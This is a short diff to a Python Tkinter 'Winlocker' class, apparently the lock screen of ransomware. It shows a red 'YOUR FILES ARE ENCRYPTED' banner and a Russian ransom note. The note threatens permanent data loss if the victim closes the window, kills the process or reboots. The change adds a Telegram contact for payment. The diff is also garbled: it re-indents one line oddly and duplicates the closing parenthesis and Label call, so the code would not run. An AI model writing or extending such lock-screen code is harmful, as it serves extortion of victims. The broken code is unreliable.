@@ -124,7 +124,7 @@ class Winlocker:
         tk.Label(frame, text="⚠ YOUR FILES ARE ENCRYPTED ⚠",
                  fg="#ff2222", bg="black", font=title_font).pack(pady=(80, 30))
 
-        msg = (
+                msg = (
             "Все ваши документы, фото, базы данных и файлы\n"
             "зашифрованы алгоритмом AES-256-GCM.\n\n"
             "Единственный способ восстановить файлы —\n"
@@ -132,7 +132,11 @@ class Winlocker:
             "Попытки закрыть окно, убить процесс,\n"
             "открыть диспетчер задач или перезагрузиться\n"
             "приведут к безвозвратной потере данных.\n\n"
+            "💰 Оплата и расшифровка: @poccu52 (Telegram)\n\n"
             "Введите пароль:"
+        )
+        tk.Label(frame, text=msg, fg="#cccccc", bg="black",
+                 font=body_font, justify="center").pack(pady=20)
         )
         tk.Label(frame, text=msg, fg="#cccccc", bg="black",
                  font=body_font, justify="center").pack(pady=20)
